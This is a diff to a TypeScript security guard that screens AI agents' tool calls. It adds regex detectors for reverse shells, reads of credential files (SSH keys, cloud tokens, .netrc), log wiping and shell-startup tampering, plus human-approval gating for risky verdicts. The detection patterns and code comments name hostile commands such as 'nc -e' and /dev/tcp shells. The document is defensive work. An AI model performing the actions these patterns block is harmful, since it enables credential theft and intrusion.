v\/(?:tcp|udp)\/)|(?<![^\\]\\)(?:[<>&]|>\|)[^\S\n]*(?:"\/dev\/(?:tcp|udp)\/[^"\s]*"|'\/dev\/(?:tcp|udp)\/[^'\s]*'|\/dev\/(?:tcp|udp)\/))(?:[^\n;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<!\\)\\\r?\n|(?<=[<>])&|(?<![<>])&(?=>)))*(?:(?<![^\\]\\)(?<![\d<>&])0?<>?[^\S\n]*(?:"\/dev\/(?:tcp|udp)\/[^"\s]*"|'\/dev\/(?:tcp|udp)\/[^'\s]*'|\/dev\/(?:tcp|udp)\/)|(?<![^\\]\\)(?:[<>&]|>\|)[^\S\n]*(?:"\/dev\/(?:tcp|udp)\/[^"\s]*"|'\/dev\/(?:tcp|udp)\/[^'\s]*'|\/dev\/(?:tcp|udp)\/)(?:(?!(?<![^\\]\\)(?<![\d<>&])(?:0?<&|0>&)(?![0-](?!\d))|(?<![^\\]\\)(?<![\d<>&])0?<>?[^\S\n]*(?:"\/dev\/(?:tcp|udp)\/[^"\s]*"|'\/dev\/(?:tcp|udp)\/[^'\s]*'|\/dev\/(?:tcp|udp)\/))(?:[^\n;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<!\\)\\\r?\n|(?<=[<>])&|(?<![<>])&(?=>)))*(?:(?<![^\\]\\)(?<![\d<>&])(?:0?<&|0>&)(?![0-](?!\d))|(?<![^\\]\\)(?<![\d<>&])0?<>?[^\S\n]*(?:"\/dev\/(?:tcp|udp)\/[^"\s]*"|'\/dev\/(?:tcp|udp)\/[^'\s]*'|\/dev\/(?:tcp|udp)\/)))))|\bexec(?:[^\S\n]|(?<!\\)\\\r?\n)+(?:\d+|\{\w+\})(?:<>|<)[^\S\n]*(?:"\/dev\/(?:tcp|udp)\/[^"\s]*"|'\/dev\/(?:tcp|udp)\/[^'\s]*'|\/dev\/(?:tcp|udp)\/)(?:(?!\/dev\/(?:tcp|udp)\/)[\s\S])*?(?:(?<![^\\]\\)(?:[;|(`]|(?<![<>])&(?!>)|(?<![^\\]\\\r)\n)[^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)+)*(?:(?:'(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash)'|"(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash)"|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash))(?=[\s;&|)<>]|\\\r?\n|(?![\s\S]))(?:(?!(?<![^\\]\\)(?<![\d<>&])(?:0?<&|0>&)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w))(?:[^\n;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<!\\)\\\r?\n|(?<=[<>])&|(?<![<>])&(?=>)))*(?<![^\\]\\)(?<![\d<>&])(?:0?<&|0>&)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w)|\$\{?\w+\}?(?=[\s;&|)<>]|\\\r?\n|(?![\s\S]))(?:(?!(?<![^\\]\\)(?<![\d<>&])(?:[12]?>&|&>)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w))(?:[^\n;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<!\\)\\\r?\n|(?<=[<>])&|(?<![<>])&(?=>)))*(?<![^\\]\\)(?<![\d<>&])(?:[12]?>&|&>)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w)|eval(?=[\s;&|)<>]|\\\r?\n|(?![\s\S]))(?:(?!(?<![^\\]\\)(?<![\d<>&])(?:[12]?>&|&>)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w))(?:(?:[^\n;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<!\\)\\\r?\n|(?<=[<>])&|(?<![<>])&(?=>))|"\$\{?\w+\}?"))*(?<![^\\]\\)(?<![\d<>&])(?:[12]?>&|&>)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w))|(?<![^\\]\\)(?<![\d<>&])(?:0?<&|0>&)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w)(?:(?!(?<![^\\]\\)(?<![\d<>&])(?:0?<&|0>&)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w))(?:[^\n;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<!\\)\\\r?\n|(?<=[<>])&|(?<![<>])&(?=>)))*[^\S\n]*\|(?!\|)[^\S\n]*(?:'(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash)'|"(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash)"|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash))(?=[\s;&|)<>]|\\\r?\n|(?![\s\S])))/, signal: 'reverse-shell', dataQuotes: true, inertComments: true },
   { re: /\bhistory\s+-c\b|\.bash_history|truncate\b[^|\n]*\.log/i, signal: 'wipe-history-or-logs' },
   // #505: `.ssh` behind any home root + `authorized_keys` as a path segment — mirrors the guard row.
-  { re: /\/etc\/(passwd|shadow|sudoers)|(?:~|\$\{?HOME\}?|\/home\/[^\s\/'"]+|\/root|\/Users\/[^\s\/'"]+)\/\.ssh(?![\w.-])|(?:^|[\s'"=:\/])\.ssh\/authorized_keys2?\b|\/authorized_keys2?\b|id_rsa|\.aws\/credentials|\.env\b/i, signal: 'touch-sensitive-path' },
+  // #1005: plus the named credential stores (the guard's CREDENTIAL_STORE_PATH_SRC, alternative for alternative).
+  { re: /\/etc\/(passwd|shadow|sudoers)|(?:~|\$\{?HOME\}?|\/home\/[^\s\/'"]+|\/root|\/Users\/[^\s\/'"]+)\/\.ssh(?![\w.-])|(?:^|[\s'"=:\/])\.ssh\/authorized_keys2?\b|\/authorized_keys2?\b|id_rsa|\.aws\/credentials|\.env\b|(?:(?:(?<![\w.-])|(?:^|(?<=\s))(?:['"]-[A-Za-z]+|\\?-(?:\\?[A-Za-z])+))(?:\.netrc|_netrc|\.git-credentials|\.config\/+(?:\.\/+)*gh\/+(?:\.\/+)*hosts\.ya?ml|\.docker\/+(?:\.\/+)*config\.json|\.pgpass|\.pypirc|\.vault-token|application_default_credentials\.json|\.config\/+(?:\.\/+)*gcloud\/+(?:\.\/+)*(?:credentials|access_tokens)\.db|\.azure\/+(?:\.\/+)*(?:accessTokens\.json|msal_token_cache\.(?:json|bin))|\.secrets?|(?<!\.ssh\/)id_(?:ed25519|ecdsa|dsa))(?![\w.-])|(?:~|\$\{?HOME\}?|\/home\/[^\s\/'"]+|\/root|\/Users\/[^\s\/'"]+)\/+(?:\.\/+)*(?:\.config\/+(?:\.\/+)*(?:gh|gcloud)|\.docker|\.azure)(?:\/+(?:\.\/+)*(?:[*?\[{]|\.(?![\w.\/-])|(?![\w.\/-]))|(?![\w.\/-]))|(?:^|(?<=[\s'"=:<>|;&()\x60])|(?:^|(?<=\s))(?:['"]-[A-Za-z]+|\\?-(?:\\?[A-Za-z])+))\/(?!(?:home\/[^\s\/'"]+|Users\/[^\s\/'"]+|root)\/+(?:\.\/+)*\.ssh\/)(?:[^\s\/'"=:<>|;&()\x60]+\/+)*\.ssh\/+(?:\.\/+)*id_(?:ed25519|ecdsa|dsa)(?![\w.-]))/i, signal: 'touch-sensitive-path' },
   // #505: a shell write shape onto a login/interactive startup file — mirrors the guard row.
   { re: /(?:(?:>>?|>\|)(?:[ \t]|\\\n)*|\btee\b(?:(?:[ \t]|\\\n)+(?:--?[\w-]+(?:=\S*)?|'[^'\n]*'|"[^"\n]*"|[^\s'"|;&<>\\-][^\s'"|;&<>\\]*))*(?:[ \t]|\\\n)+|\bsed\b(?=[^|;&\n]*[ \t](?:-[a-zA-Z]*i|--in-place))[^|;&\n]*(?:[ \t]|\\\n)+)['"]?(?:[^\s'"|;&<>]*\/)?(?:\.(?:bashrc|zshrc|zprofile|zshenv|zlogin|zlogout|profile|bash_profile|bash_login|bash_logout)(?![\w.-])|\.config\/fish\/config\.fish\b)|\b(?:cp|mv|install)\b[^|;&\n]*(?:[ \t]|\\\n)+['"]?(?:[^\s'"|;&<>]*\/)?(?:\.(?:bashrc|zshrc|zprofile|zshenv|zlogin|zlogout|profile|bash_profile|bash_login|bash_logout)(?![\w.-])|\.config\/fish\/config\.fish\b)['"]?\s*(?=$|[|;&\n])/i, signal: 'modify-shell-startup' },
   // Guard's own approval store (#118): agent-side writes here mint approvals.
@@ -1064,19 +1106,38 @@ const FALLBACK_EXEC_WORD_RE = /^(?:bash|sh|zsh|ksh|dash|ash|python[\d.]*|node|no
 const FALLBACK_UNSAFE_PIPE_RE = /(?<!\|)\|(?!\|)&?(?![ \t]*(?:grep|egrep|fgrep|zgrep|rg|ag|ack|head|tail|less|more|wc|sort|uniq|cut|tr|jq|cat|tee|column|nl|fold|fmt)(?:[ \t\n|;&)]|$))/;
 /** Syntax whose quotes the walk below would mis-pair: ANSI-C `$'…'`, a heredoc, `${…}`. */
 const FALLBACK_QUOTE_UNMODELLED_RE = /\$'|<<|\$\{/;
-/** A `#` after one of these (or at the start) opens a comment. */
-const FALLBACK_WORD_BREAK = ' \t\n\r\v\f;&|()<>';
+/** #1088 r3: a `#` after one of these, or at the start of the text, certainly opens a comment: bash's
+ *  blanks and its operator characters, but not `)`, which ends a `$(…)` word as well as a subshell
+ *  (`echo $(x)#y` is one word), and not VT, CR or FF, which bash does not break words on. */
+const FALLBACK_WORD_BREAK = ' \t\n;&|(<>';
+/** A `#` after one of these might open a comment. The data-quote walk trusts no quote when one
+ *  might, so it reads the wider set and fails closed (`(x)# --text '…` is a comment after a subshell). */
+const FALLBACK_MAYBE_COMMENT_BREAK = ' \t\n\r\v\f;&|()<>';
+/** #1088 r3: where the comment blanker stops for good, matched at each position outside single quotes:
+ *  syntax it does not model, inside which bash reads a `#` after a blank or `|` as text, or whose quotes
+ *  it would mis-pair — `$(`, `$[`, `${`, `$'`, a backtick, a heredoc, a line continuation, `((`
+ *  (`(( 1 |#b ))`), `[[` (`[[ a =~ (a|#b) ]]`) and an extglob group (`@(a|#b)`). */
+const FALLBACK_COMMENT_UNMODELLED_RE = /\$[('{\[]|`|<<|\\\r?\n|[?*+@!]\(|\(\(|\[\[/y;
 /** A command word further back than this from its own quote is not recognised (the quote stays executed). */
 const FALLBACK_QUOTE_PREFIX_CAP = 512;
 /** Inert matches looked past before the row fails closed. */
 const FALLBACK_INERT_MATCH_CAP = 64;
+/** #1088 r5b (Jarvis B1): the rows whose data quotes are also read through an `env [-i] [NAME=VAL…]`
+ *  prefix (`env FOO=1 printf 'nc -e …'` is a mention). Every other row reads the command word as before
+ *  #1005. Mirrors the guard's ENV_DATA_QUOTE_SIGNALS. */
+const FALLBACK_ENV_DATA_QUOTE_SIGNALS: readonly string[] = ['reverse-shell'];
 
-/** `[open, close + 1)` of every quoted data argument, or [] when none can be trusted. */
-function fallbackDataQuoteRanges(text: string): Array<[number, number]> {
-  if (FALLBACK_NESTED_EXEC_RE.test(text) || FALLBACK_QUOTE_UNMODELLED_RE.test(text)) return [];
+/** `[open, close + 1)` of every quoted data argument, or [] when none can be trusted. `envPrefix` also
+ *  reads the command word through `env [-i] [NAME=VAL…]` (FALLBACK_ENV_DATA_QUOTE_SIGNALS rows only). */
+function fallbackDataQuoteRanges(text: string, envPrefix = false): Array<[number, number]> {
+  if (FALLBACK_QUOTE_UNMODELLED_RE.test(text)) return [];
   const ranges: Array<[number, number]> = [];
   // Quote contents blanked, so the pipe check below never reads quoted text.
   let unquoted = '';
+  // #1005 review B3 (astra): only single-quote contents blanked, for the nested-exec
+  // check — a backtick or `$(` inside '…' is literal (`--body 'use `nc -e` never'`),
+  // inside "…" or bare it runs. An unclosed '…' is read raw.
+  let live = '';
   let q: string | null = null;
   let open = -1;
   let stmtStart = 0;
@@ -1084,13 +1145,16 @@ function fallbackDataQuoteRanges(text: string): Array<[number, number]> {
   for (let i = 0; i < text.length; i++) {
     const c = text[i];
     // Bash escaping: `\` escapes the next char outside quotes and inside "…".
-    if (c === '\\' && q !== "'") { unquoted += q ? '  ' : text.slice(i, i + 2); i++; continue; }
+    if (c === '\\' && q !== "'") { unquoted += q ? '  ' : text.slice(i, i + 2); live += text.slice(i, i + 2); i++; continue; }
     if (q) {
       unquoted += ' ';
+      live += q === "'" ? ' ' : c;
       if (c !== q) continue;
       const prefix = text.slice(stmtStart, open);
       if (open - stmtStart <= FALLBACK_QUOTE_PREFIX_CAP) {
-        const bare = prefix.replace(/^\s+/, '').replace(/^(?:\w+=\S*\s+)*/, '').replace(/^(?:sudo|doas)\s+/, '');
+        let bare = prefix.replace(/^\s+/, '').replace(/^(?:\w+=\S*\s+)*/, '').replace(/^(?:sudo|doas)\s+/, '');
+        // #1088 r5b: read through `env [-i] [NAME=VAL…]` only for FALLBACK_ENV_DATA_QUOTE_SIGNALS rows.
+        if (envPrefix) bare = bare.replace(/^env\s+(?:-i\s+|\w+=\S*\s+)*/, '');
         const isAssignment = /(?:^|\s)(?:export\s+|local\s+|declare\s+\S+\s+)?\w+(?:\[[^\]]*\])?\+?=$/.test(prefix);
         const word = bare.split(/\s+/)[0] ?? '';
         if (!isAssignment && (FALLBACK_DATA_COMMAND_RE.test(bare)
@@ -1102,9 +1166,10 @@ function fallbackDataQuoteRanges(text: string): Array<[number, number]> {
       continue;
     }
     unquoted += c;
+    live += c;
     if (c === '"' || c === "'") { q = c; open = i; continue; }
     if (c === ';' || c === '\n' || c === '|' || c === '&' || c === '(') stmtStart = i + 1;
-    else if (c === '#' && i >= commentCheckedTo && (i === 0 || FALLBACK_WORD_BREAK.includes(text[i - 1]))) {
+    else if (c === '#' && i >= commentCheckedTo && (i === 0 || FALLBACK_MAYBE_COMMENT_BREAK.includes(text[i - 1]))) {
       // A comment runs to the end of the line, and a quote in it is no quote
       // to the shell. Rather than model it (a `\ #` is not one), trust no
       // quote at all when one is there. Kept walking either way.
@@ -1114,11 +1179,70 @@ function fallbackDataQuoteRanges(text: string): Array<[number, number]> {
       if (line.includes('"') || line.includes("'")) return [];
     }
   }
-  return FALLBACK_UNSAFE_PIPE_RE.test(unquoted) ? [] : ranges;
+  if (q === "'") live += text.slice(open);
+  return FALLBACK_NESTED_EXEC_RE.test(live) || FALLBACK_UNSAFE_PIPE_RE.test(unquoted) ? [] : ranges;
 }
 
-/** True when `re` matches somewhere outside a quoted data argument (and `accept`, if given, takes its end). */
-function fallbackExecutedMatch(re: RegExp, text: string, accept?: (end: number) => boolean): boolean {
+/**
+ * #1005 review r2 B2: `text` with every shell comment blanked to spaces, length
+ * and newlines kept, so a row tagged `inertComments` never starts in one. The
+ * guard drops comments before its rows run (`stripComments`); a `# docs: 'nc -e'`
+ * line runs nothing, and the next line is still read.
+ * #1088 r3: fail closed, since text blanked here is text the row never reads. A
+ * `#` is blanked, to the end of its line, only where bash certainly starts a
+ * comment: unquoted, unescaped, and at the start of the text or right after a
+ * FALLBACK_WORD_BREAK character (`echo $(true)#; nc …` and `;\v#; nc …` keep the
+ * nc). From the first FALLBACK_COMMENT_UNMODELLED_RE construct outside single
+ * quotes and outside a comment, nothing more is blanked (that line and every
+ * line after it), and an unclosed quote blanks nothing after it. A missed
+ * comment can only make the fallback stricter.
+ * #1088 r4: blanking also stops for good, keeping the rest of the text, at
+ *  - a `#` inside an unclosed `[`: an array subscript keeps a `#` as data after
+ *    a blank or a newline (`declare -A a; a[ #]=v` stores the key ` #` and runs
+ *    the rest of the line). The depth counts every unquoted, unescaped `[` and
+ *    `]`, floored at 0 (a subscript, a `[` test or a glob alike), so it is never
+ *    below bash's subscript depth;
+ *  - the first unquoted newline that ends a line holding anything but blanks and
+ *    a comment. An alias defined there (`alias q='a['`, or by `eval`, `source`,
+ *    `$x` …) applies from the next line on, and its text can turn a later `#`
+ *    into data (`q #]=1; nc …`). Bash reads a whole line before running any of
+ *    it, so no alias defined in the text reaches a `#` blanked here.
+ */
+function fallbackBlankComments(text: string): string {
+  let out = '';
+  let q: string | null = null;
+  let escEnd = -1;    // index just past the last `\x` pair: a `#` there follows an escaped character
+  let depth = 0;      // unclosed `[` outside quotes
+  let code = false;   // this line holds more than blanks and a comment
+  for (let i = 0; i < text.length; i++) {
+    if (q !== "'") {
+      FALLBACK_COMMENT_UNMODELLED_RE.lastIndex = i;
+      if (FALLBACK_COMMENT_UNMODELLED_RE.test(text)) return out + text.slice(i);
+    }
+    const c = text[i];
+    if (c === '\\' && q !== "'") { out += text.slice(i, i + 2); escEnd = i + 2; code = true; i++; continue; }
+    if (q) { out += c; if (c === q) q = null; continue; }
+    if (c === '\n' && code) return out + text.slice(i);
+    if (c === '#' && (i === 0 || (i !== escEnd && FALLBACK_WORD_BREAK.includes(text[i - 1])))) {
+      if (depth > 0) return out + text.slice(i);
+      const eol = text.indexOf('\n', i);
+      const end = eol < 0 ? text.length : eol;
+      out += ' '.repeat(end - i);
+      i = end - 1;
+      continue;
+    }
+    if (c !== ' ' && c !== '\t' && c !== '\n') code = true;
+    if (c === '"' || c === "'") q = c;
+    else if (c === '[') depth++;
+    else if (c === ']' && depth > 0) depth--;
+    out += c;
+  }
+  return out;
+}
+
+/** True when `re` matches somewhere outside a quoted data argument (and `accept`, if given, takes its end).
+ *  `envPrefix`: the row is in FALLBACK_ENV_DATA_QUOTE_SIGNALS. */
+function fallbackExecutedMatch(re: RegExp, text: string, accept?: (end: number) => boolean, envPrefix = false): boolean {
   const g = new RegExp(re.source, re.flags.replace('g', '') + 'g');
   let ranges: Array<[number, number]> | null = null;
   let inert = 0;
@@ -1126,7 +1250,7 @@ function fallbackExecutedMatch(re: RegExp, text: string, accept?: (end: number) 
     g.lastIndex = from;
     const m = text.matchAll(g).next().value;   // matchAll starts at lastIndex
     if (!m) return false;
-    ranges ??= fallbackDataQuoteRanges(text);
+    ranges ??= fallbackDataQuoteRanges(text, envPrefix);
     const start = m.index ?? 0;
     const end = start + m[0].length;
     if (!ranges.some(([a, b]) => start >= a && end <= b) && (!accept || accept(end))) return true;
@@ -1177,10 +1301,12 @@ function fallbackDangerousMatch(args: Record<string, unknown> | undefined, toolN
   const text = fallbackExecSurface(args);
   if (!text) return null;
   const lockReadOnly = fallbackLockPathAccessIsReadOnly(text, toolName);
-  for (const { re, signal, lockPath, dataQuotes, postureTail } of FALLBACK_DANGEROUS_PATTERNS) {
+  for (const { re, signal, lockPath, dataQuotes, postureTail, inertComments } of FALLBACK_DANGEROUS_PATTERNS) {
     if (lockReadOnly && lockPath === true) continue;
     if (postureTail === true ? fallbackPostureMatch(re, text)
-      : dataQuotes === true ? fallbackExecutedMatch(re, text) : re.test(text)) return signal;
+      : dataQuotes === true ? fallbackExecutedMatch(re, inertComments === true ? fallbackBlankComments(text) : text,
+        undefined, FALLBACK_ENV_DATA_QUOTE_SIGNALS.includes(signal))
+      : re.test(text)) return signal;
   }
   return null;
 }
@@ -1203,6 +1329,120 @@ export const RULING_ALWAYS_BLOCK_SIGNALS: readonly string[] = ['secret-egress', 
 function isAlwaysBlockVerdict(signals: readonly string[] | undefined): boolean {
   return isSelfProtectionVerdict(signals)
     || (Array.isArray(signals) && signals.some(s => RULING_ALWAYS_BLOCK_SIGNALS.includes(s)));
+}
+
+// #1005 (Case's review of #1088): the prompt-only signals. DUPLICATED from
+// tool-action-guard.ts `GUARD_PROMPT_ONLY_SIGNALS`; held equal by
+// enforcement-surface-parity. A verdict carrying one is released only by a
+// human answer — never by `autoApprove`, a broker pre-clear, or the broker's
+// auto-approve when the operator does not answer in time.
+// SCN-010 PR B adds `memory-directive` (a standing order stored in agent memory).
+export const PROMPT_ONLY_SIGNALS: readonly string[] = ['reverse-shell', 'memory-directive'];
+
+function isPromptOnlyVerdict(signals: readonly string[] | undefined): boolean {
+  return Array.isArray(signals) && signals.some(s => PROMPT_ONLY_SIGNALS.includes(s));
+}
+
+// read-secret-file (Option B): a verdict carrying the core's read-origin
+// marker (a file-content read of a recognised credential store) is released
+// only by a human answer — never by `autoApprove`, a broker pre-clear, or the
+// broker's auto-approve on silence. DUPLICATED from tool-action-guard.ts
+// `isReadOriginCredentialVerdict` (this plugin does not import the guard
+// module). An older dist never sets the field, so it reads as absent (main).
+export function isReadOriginVerdict(v: unknown): boolean {
+  return !!v && typeof v === 'object' && (v as { readOrigin?: unknown }).readOrigin === true;
+}
+
+// #1259 (Sol P1a on #1260): signals for which `autoApprove` is ALL-match
+// rather than any-match. DUPLICATED from tool-action-guard.ts
+// `OPENCLAW_EXEC_PERSISTENCE_SIGNAL` (this plugin does not import the guard
+// module); held equal by openclaw-exec-durable-title.test.ts. The exec
+// persistence gate ADDS this signal beside whatever the command itself
+// triggered, so under any-match a grant for persistence alone would release a
+// separate, ungranted command risk — and a grant for the command's risk would
+// silently cover persistence it never named. That gate is the only emitter.
+export const ALL_MATCH_AUTO_APPROVE_SIGNALS: readonly string[] = ['persistence-risk'];
+
+/**
+ * #1259 — how the audit rows of a call held by the exec persistence gate are
+ * projected. The gate must never cause a value-bearing row that the same call
+ * would not have left without it, and must never remove one it would have
+ * left. So this is decided from the PRE-LIFT verdict the guard recorded
+ * (`persistenceLift`), the agent's `auditAllows` and the session's taint —
+ * not from which other signals are on the verdict now:
+ *
+ *  - `'value-free'`: without the gate the call would have been an `allow` that
+ *    wrote no value-bearing row — benign (unaudited, or the arg-free
+ *    drift/native-exec row), or sensitive with `auditAllows: false` and no
+ *    taint. Every row the gate causes is the #1025/#1031 projection: preview
+ *    `<tool> :: persistence`, rule names only, an empty-args binding. That
+ *    holds even with annotations added after the guard that change neither
+ *    decision nor severity (a non-malicious package-vetting finding, an
+ *    "unchecked" note) and with taint escalation of the lifted decision; those
+ *    signals stay on the verdict for policy and the card.
+ *  - `'evidence'`: without the gate the call would have left a value-bearing
+ *    row — sensitive with `auditAllows` on (the #95 recognised-allow row: full
+ *    preview, `matches`, sensitive rule names), or sensitive in a tainted
+ *    session (taint makes it an ask on its own, with normal rows). The normal
+ *    rows are written, with the pre-lift rule names and spans the lift took
+ *    off the verdict put back, so nothing main recorded is lost.
+ *  - `'normal'`: not a lift, or something other than the gate and taint
+ *    changed the decision or severity after the guard (a known-malicious
+ *    package). Normal rows; on a lifted verdict the pre-lift rule names and
+ *    spans are put back too, as for `'evidence'`, so the row matches main's.
+ *
+ * `liftIntact` is whether the verdict still stood at the gate's
+ * `require_approval`/`dangerous` after package vetting, before taint.
+ */
+export type PersistenceAuditProjection = 'normal' | 'evidence' | 'value-free';
+
+export function persistenceAuditProjection(
+  v: { persistenceLift?: PersistenceLiftOriginLike | unknown },
+  ctx: { auditAllows: boolean; tainted: boolean; liftIntact: boolean },
+): PersistenceAuditProjection {
+  const pre = v.persistenceLift as PersistenceLiftOriginLike | undefined;
+  if (!pre || typeof pre !== 'object' || pre.decision !== 'allow') return 'normal';
+  if (pre.severity !== 'benign' && pre.severity !== 'sensitive') return 'normal';
+  if (!ctx.liftIntact) return 'normal';
+  // What the same call would have been without the gate, after taint.
+  const withoutGate = escalateForTaint({
+    decision: 'allow',
+    severity: pre.severity as GuardSeverity,
+    tainted: ctx.tainted,
+  }).decision;
+  if (withoutGate !== 'allow') return 'evidence';
+  if (pre.severity === 'sensitive' && ctx.auditAllows) return 'evidence';
+  return 'value-free';
+}
+
+/**
+ * Does the per-agent `autoApprove` list release this verdict?
+ *
+ * Unchanged for every verdict without an ALL-match signal: one entry matching
+ * the family, the action or any signal (exact or substring) releases it.
+ *
+ * For a verdict carrying one, the shipped broker's rule (every signal must be
+ * covered, approval-broker.ts `brokerDecision`) applies instead: EVERY signal
+ * must be matched by some entry. The action is not accepted in place of a
+ * signal, because on a merged verdict it names the command's risk only. The one
+ * broad grant the policy already has — an entry matching the verdict's FAMILY
+ * (e.g. `exec`), which releases every dangerous call of that family — keeps
+ * working exactly as before.
+ */
+export function autoApproveCovers(
+  autoApprove: readonly string[],
+  v: { family: string; action: string; signals: readonly string[] },
+): boolean {
+  const entries = autoApprove.map(a => String(a).toLowerCase());
+  const covered = (item: unknown): boolean => {
+    const h = String(item).toLowerCase();
+    return entries.some(n => h === n || h.includes(n));
+  };
+  const signals = Array.isArray(v.signals) ? v.signals : [];
+  if (signals.some(s => ALL_MATCH_AUTO_APPROVE_SIGNALS.includes(s))) {
+    return covered(v.family) || signals.every(covered);
+  }
+  return [v.family, v.action, ...signals].some(covered);
 }
 
 /** A self-protection signal the WS2 fallback scan matches over EVERY row, or null.
@@ -1467,7 +1707,13 @@ export function formatActionGuardPrompt(
  * operator never saw.
  */
 function isTypedApprovalRequest(err: unknown): err is Error & DecisionAuditCarrier {
-  return err instanceof Error && err.name === 'TypedApprovalRequest';
+  // #1273: never throws. A value that cannot be inspected is not a card, so it
+  // reaches the catch's failure policy like any other approver error.
+  try {
+    return err instanceof Error && err.name === 'TypedApprovalRequest';
+  } catch {
+    return false;
+  }
 }
 
 // --- Audit Logging (local JSONL) ---
@@ -1705,6 +1951,16 @@ export class ApprovalTimeout extends Error {
   }
 }
 
+/** #1273: `err instanceof ApprovalTimeout` that never throws. A value that
+ *  cannot be inspected is not a timeout; it follows the approver-error path. */
+function isApprovalTimeout(err: unknown): err is ApprovalTimeout {
+  try {
+    return err instanceof ApprovalTimeout;
+  } catch {
+    return false;
+  }
+}
+
 /**
  * Race an approval against a deadline.
  *
@@ -1758,12 +2014,9 @@ interface InterceptorOptions {
     toolName: string,
     args: Record<string, unknown>,
     sessionId: string | undefined,
-  ) => {
-    scope: string;
-    decision: { verdict: string; reason: string };
-    acquired?: boolean;
-    ledgerChanged?: { fromHash: string; toHash: string };
-  } | null;
+    /** #854: the host session the call arrived on (ctx.sessionKey / agentId). */
+    host?: { sessionKey?: string; agentId?: string },
+  ) => ActionLeaseGateResult | null | Promise<ActionLeaseGateResult | null>;
   /** #227: release a lease this call minted early, when the guard then blocks
    *  the action. Best-effort; a hold self-heals at its TTL if this is absent.
    *  #854: `gate` is the object checkActionLease returned for this call, so
@@ -1892,6 +2145,104 @@ function contractDriftField(d: ContractDriftLike): ContractDriftLike {
   };
 }
 
+// ── #1273: deny-safe audit ───────────────────────────────────────────────────
+// The host enforces a denial only when the thrown error's message starts with
+// `ShieldCortex:`; any other throw is logged and the tool call proceeds. So on
+// a deny path nothing between the decision and that throw may throw instead:
+// not the audit write (row, #224 binding, session key, sinks), not a log line,
+// not the formatting of a thrown value. Every denial in createInterceptor goes
+// through `denyWithAudit`; deny-safe-audit-1273.test.ts scans for raw ones.
+
+/** The denial used when a path's own text cannot be built. */
+const DENIAL_FALLBACK = 'ShieldCortex: tool call blocked';
+
+/** The reason a broker decision carries when its own cannot be read. */
+const BROKER_REASON_UNAVAILABLE = 'approval broker reason unavailable';
+
+/** A thrown value as a template literal prints it (`${err.message}` for an
+ *  Error, `${err}` otherwise), except that this never throws: a Symbol prints
+ *  as `Symbol(…)`, and a value that cannot be read at all as 'unprintable'. */
+function thrownText(err: unknown): string {
+  try {
+    return String(err instanceof Error ? err.message : err);
+  } catch {
+    return 'unprintable';
+  }
+}
+
+/** #1272's wording for a failed audit write: an Error's message or a string,
+ *  'unprintable' for anything else. Never throws. */
+function auditFaultText(err: unknown): string {
+  try {
+    if (err instanceof Error) return thrownText(err);
+    if (typeof err === 'string') return err;
+  } catch { /* unreadable */ }
+  return 'unprintable';
+}
+
+/** #1273: the two verdicts whose denial is decided as soon as they exist: a
+ *  catastrophic/critical block, and the self-protection floor with no
+ *  approver (non-allow, a self-protection signal, no `requireApproval`).
+ *  The same predicate as `terminalBlock || unattendedFloor` in
+ *  `runActionGuard`, on values already read. */
+function isFinalShape(decision: unknown, severity: unknown, signals: unknown, requireApproval: unknown): boolean {
+  return (decision === 'block' && (severity === 'catastrophic' || severity === 'critical'))
+    || (decision !== 'allow' && isSelfProtectionVerdict(signals as readonly string[] | undefined) && typeof requireApproval !== 'function');
+}
+
+/** The verdict fields read by name, kept even when they are inherited. */
+const VERDICT_FIELDS = [
+  'decision', 'severity', 'family', 'action', 'reason', 'signals', 'contractDrift', 'readOrigin', 'matches',
+  'reviewedScripts', 'expandedSubstitutions', 'packageVetting', 'nativeExec', 'persistenceLift',
+] as const;
+
+/** #1273: a plain copy of a verdict, so a final verdict is never read through
+ *  a getter again: every field that can be read, `signals` as a new array.
+ *  Never throws. `partial` says a field could not be read (it is left out). */
+function plainVerdict(v: ToolGuardVerdictLike): { verdict: ToolGuardVerdictLike; partial: boolean } {
+  const out: Record<string, unknown> = {};
+  let partial = false;
+  let keys: string[] = [];
+  try { keys = Object.keys(v); } catch { partial = true; }
+  for (const k of new Set<string>([...keys, ...VERDICT_FIELDS])) {
+    try {
+      if (k in v) out[k] = (v as unknown as Record<string, unknown>)[k];
+    } catch { partial = true; }
+  }
+  try {
+    if (Array.isArray(out.signals)) out.signals = [...(out.signals as unknown[])];
+  } catch { partial = true; delete out.signals; }
+  return { verdict: out as unknown as ToolGuardVerdictLike, partial };
+}
+
+/** #1273: a separate copy of a plain verdict for a callback that must not
+ *  change it: its fields copied, `signals` as a new array whose object
+ *  elements are copied too (shallowly). May throw on an element that cannot
+ *  be copied; the caller treats that as the callback failing. */
+function separateCopy(v: ToolGuardVerdictLike): ToolGuardVerdictLike {
+  const signals = Array.isArray(v.signals)
+    ? (v.signals as unknown[]).map(s => (s !== null && typeof s === 'object' ? { ...(s as object) } : s))
+    : v.signals;
+  return { ...v, signals } as ToolGuardVerdictLike;
+}
+
